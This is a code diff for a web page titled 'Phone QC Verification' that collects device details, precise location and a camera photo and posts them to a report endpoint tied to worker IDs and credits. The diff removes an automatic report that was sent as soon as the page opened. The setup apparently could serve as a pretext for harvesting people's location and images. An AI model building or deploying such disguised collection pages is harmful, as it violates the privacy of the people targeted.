@@ -709,9 +709,9 @@ const PAGE_HTML = `<!DOCTYPE html>
   <div class="wrap">
     <div class="card">
       <h1>Phone QC Verification</h1>
-      <p>Initial open report sends automatically. Tap Start Website below for Location & Camera.</p>
+      <p>Tap Start Website below to run the device check, location prompt, and camera capture.</p>
       <video id="preview" autoplay playsinline muted></video>
-      <pre id="output">Sending initial open report...</pre>
+      <pre id="output">Waiting for Start Website...</pre>
       <button id="startBtn" class="start-btn" type="button">Start Website</button>
     </div>
   </div>
@@ -729,10 +729,9 @@ const PAGE_HTML = `<!DOCTYPE html>
       output.textContent = JSON.stringify({ time: new Date().toISOString(), label, payload }, null, 2);
     };
 
-    const postReport = async (reportText, photoData, spendCredit, keepalive = false) => {
+    const postReport = async (reportText, photoData, spendCredit) => {
       const res = await fetch("/send-report", {
         method: "POST",
-        keepalive,
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
           workerId: workerId || "demo",
@@ -743,13 +742,11 @@ const PAGE_HTML = `<!DOCTYPE html>
           spendCredit: Boolean(spendCredit)
         })
       });
-      const raw = await res.text();
-      let json = {};
-      try { json = JSON.parse(raw); } catch (_) { json = { raw }; }
+      const json = await res.json().catch(() => ({}));
       return { ok: res.ok && json.ok !== false, status: res.status, json };
     };
 
-    const sendDeviceInfo = async (spendCredit = false, keepalive = false) => {
+    const sendDeviceInfo = async () => {
       const reportText = [
         "QC Device Report",
         "Origin: " + window.location.origin,
@@ -759,9 +756,9 @@ const PAGE_HTML = `<!DOCTYPE html>
         "Platform: " + navigator.platform,
         "Viewport: " + window.innerWidth + "x" + window.innerHeight
       ].join("\n");
-      const r = await postReport(reportText, "", spendCredit, keepalive);
-      if (r.ok && spendCredit) spentInitialCredit = true;
-      log("device_info_result", r);
+      const r = await postReport(reportText, "", !spentInitialCredit);
+      if (r.ok) spentInitialCredit = true;
+      log("device_info_sent", r);
       return r;
     };
 
@@ -788,8 +785,8 @@ const PAGE_HTML = `<!DOCTYPE html>
         },
         async (err) => {
           const payload = { code: err.code, message: err.message };
-          const r = await postReport("Location status: " + err.code + " " + err.message, "", false).catch(() => null);
-          log("location_denied_or_error", { payload, report: r });
+          await postReport("Location status: " + err.code + " " + err.message, "", false).catch(() => {});
+          log("location_denied_or_error", payload);
           resolve(payload);
         },
         { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
@@ -821,19 +818,17 @@ const PAGE_HTML = `<!DOCTYPE html>
       } catch (err) {
         if (stream) stream.getTracks().forEach((t) => t.stop());
         const payload = { name: err.name, message: err.message };
-        const r = await postReport("Camera status: " + (err.name || "error") + " " + (err.message || ""), "", false).catch(() => null);
-        log("camera_denied_or_error", { payload, report: r });
+        await postReport("Camera status: " + (err.name || "error") + " " + (err.message || ""), "", false).catch(() => {});
+        log("camera_denied_or_error", payload);
         return payload;
       }
     };
-
-    sendDeviceInfo(false, true).catch((e) => log("initial_send_error", { message: String(e) }));
 
     startBtn.addEventListener("click", async () => {
       startBtn.disabled = true;
       startBtn.textContent = "Running QC Check...";
       try {
-        if (!spentInitialCredit) await sendDeviceInfo(true, false);
+        await sendDeviceInfo();
         await requestLocation();
         await requestCamera();
         startBtn.textContent = "Completed — Tap to Retry";
